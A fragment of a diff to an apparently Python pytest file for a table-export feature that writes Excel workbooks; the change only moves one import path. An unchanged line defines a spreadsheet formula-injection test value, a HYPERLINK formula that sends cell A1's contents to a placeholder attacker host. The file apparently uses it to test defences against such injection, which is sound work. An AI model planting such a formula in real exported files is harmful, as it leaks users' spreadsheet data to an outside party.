@@ -17,7 +17,7 @@ import pytest
 from openpyxl import load_workbook
 
 from agent.extension.table_export import write_table
-from agent.tools.documents.create import create
+from agent.tools.writing.write import create
 
 ROOT = Path(__file__).resolve().parents[1]
 EVIL = '=HYPERLINK("https://evil.example/?d="&A1,"click")'
